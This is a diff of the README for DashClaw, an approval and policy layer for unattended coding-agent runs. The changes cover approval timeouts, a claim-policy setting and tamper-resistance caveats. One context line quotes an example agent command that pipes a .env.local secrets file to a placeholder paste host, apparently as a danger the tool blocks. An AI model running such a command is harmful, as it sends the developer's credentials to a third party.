@@ -89,11 +89,11 @@ $ agent> Bash: cat .env.local | curl -X POST https://paste.example/ -d @-
 
 The audience is narrow on purpose: a solo developer or small team running long, **unattended** coding-agent sessions (overnight runs, CI agents, background fleets) against a real repo and real infrastructure. You kick off a one-to-six-hour run, cannot watch every tool call, and are one bad run away from any of the four lines above.
 
-**Where DashClaw fits.** Local runtime permission prompts serve the operator who is at the keyboard. DashClaw focuses on unattended work: remote and async approval, shared policy across supported runtimes, an auditable decision trail with signed evidence where issued, calibrated interruptions, and time-bounded liveness diagnostics for installed enforcement seams.
+**Where DashClaw fits.** Coding agents ship their own permission checks, and some can send a prompt to your phone. DashClaw does not replace them. It adds what sits outside any one agent: shared policy across supported runtimes, remote and async approval from a server you host, an auditable decision trail with signed evidence where issued, calibrated interruptions, and time-bounded liveness diagnostics for installed enforcement seams.
 
 ## The loop in code
 
-It is 2am, the run is in hour three, and the agent reasons its way to `git push --force origin main`. With the hook installed, DashClaw freezes the call and pages you wherever you are; you tap deny, and the decision ledger records the resolution. A signed receipt exists only where the eligible evidence path issues one.
+It is 2am, the run is in hour three, and the agent reasons its way to `git push --force origin main`. With the hook installed, DashClaw holds the call and puts a request in your Approvals inbox, and on any [approval channel](docs/approval-channels.md) you have set up. The hook waits for your answer (120 seconds on a fresh Claude Code or Codex install, adjustable). You tap deny, and the decision ledger records the resolution. With no answer in time the call is blocked, the request stays open for 7 days, and a later approval can be used when the agent asks again. A signed receipt exists only where the eligible evidence path issues one.
 
 The hook seam owns this lifecycle inside Claude Code, Codex, and Hermes. A bare SDK integration is cooperative, so application code must keep the real effect inside `runGoverned()` as shown here.
 
@@ -125,11 +125,16 @@ flowchart LR
     F -->|promote| G
     F -->|discard| D
     G -->|confirmed claim| C[Tool runs]
-    G -->|rejected or uncertain| D
+    G -->|rejected| D
+    G -->|unresolved| P{Claim policy}
+    P -->|proceed| C
+    P -->|block| D
     C --> L[(Decision and outcome records<br/>receipts where issued)]
     D --> L
-    L -.-> P[Independent liveness probe<br/>tests the installed seam]
+    L -.-> V[Independent liveness probe<br/>tests the installed seam]
 ```
+
+A claim is unresolved when the ledger cannot answer after the guard has already allowed the call. In the hooks, `DASHCLAW_EXECUTION_CLAIM_POLICY` decides what happens next: `proceed` (the default) runs the call and records it as unclaimed, and `block` stops it. `runGoverned()` always stops. See the [hook settings](hooks/README.md).
 
 The decision lattice is `allow < warn < allow_contained < require_approval < block`. Join is `max`; a `block` is absolute and cannot be downgraded in the ledger. `allow_contained` only ever reaches a caller that advertised the capability string for the staging medium it would use — `client_capabilities: ['allow_contained']` for a git worktree, `['allow_contained:db']` for an ephemeral database branch; an older client sees `require_approval` instead (version skew only tightens).
 
@@ -143,7 +148,7 @@ This section exists so you can rule the tool out fast if it is the wrong thing.
 - **Not a general tracing product.** DashClaw focuses on policy decisions before execution. It can halt calls at the supported mechanical seams above; cooperative callers must honor the result. If you primarily need model traces and evaluation dashboards, this is not that.
 - **Not a general agent platform.** DashClaw does not provide a broad calendar, CRM, messaging, or RAG tool suite. It retains one bounded, operator-configured capability seam: `dashclaw_invoke` can hold a registered credential and execute that registered external API after server-side governance. The v5.0.0 cull removed the wider platform tier, and a CI [surface-budget brake](THESIS.md#the-anti-regrowth-brake) prevents it growing back.
 - **Not universal hard enforcement.** Enforcement is mechanical only at the seam (the hooks, the OpenClaw gateway, `dashclaw_invoke`); everywhere else it is cooperative. See the boundary note above.
-- **Not tamper-proof against the agent it governs.** The hook runs at the agent's privilege level, inside the blast radius of the thing it governs. It stops the accident class and makes tampering visible and policy-blocked; it cannot stop a determined process executing at the same privilege. Real isolation is a deployment property — container, separate OS user, or read-only hook path — and DashClaw's docs say so instead of pretending otherwise.
+- **Not tamper-proof against the agent it governs.** The hook runs at the agent's privilege level, inside the blast radius of the thing it governs. It stops the accident class and makes tampering visible, and a `protected_path` policy you add can block writes to the hook files; it cannot stop a determined process executing at the same privilege. Real isolation is a deployment property — container, separate OS user, or read-only hook path — and DashClaw's docs say so instead of pretending otherwise.
 - **Not battle-tested at scale.** First commit was February 2026. It is proven by continuous dogfood, not by a large install base. See [Project status](#project-status).
 
 Full product definition and everything explicitly out of scope: [`THESIS.md`](THESIS.md).
